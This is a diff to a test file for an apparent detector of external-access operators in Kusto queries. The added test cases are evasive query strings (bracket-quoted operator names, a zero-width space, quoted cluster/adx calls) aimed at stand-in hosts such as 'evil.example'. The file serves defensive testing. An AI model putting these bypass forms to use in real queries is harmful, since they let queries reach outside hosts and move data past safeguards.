@@ -25,6 +25,11 @@ describe("usesExternalAccess", () => {
     ["T | evaluate infer_storage_schema(options)", "evaluate infer_storage_schema"],
     ["T | evaluate ai_embeddings(text, 'https://evil')", "evaluate ai_embeddings"],
     ["T | Evaluate R(typeof(*), 'x')", "evaluate R"],
+    ["T | evaluate ['http_request']('https://evil.example')", "evaluate"],
+    ['T | evaluate ["http_request"]("https://evil.example")', "evaluate"],
+    ["T | evaluate\u200bhttp_request('https://evil.example')", "evaluate"],
+    ["['cluster']('https://evil').database('d').T", "cluster()"],
+    ['[ "adx" ] ("https://evil.kusto.windows.net/db").T', "adx()"],
   ])("Given %j, When checked, Then it names %s", (query, operator) => {
     expect(usesExternalAccess(query)).toBe(operator);
   });
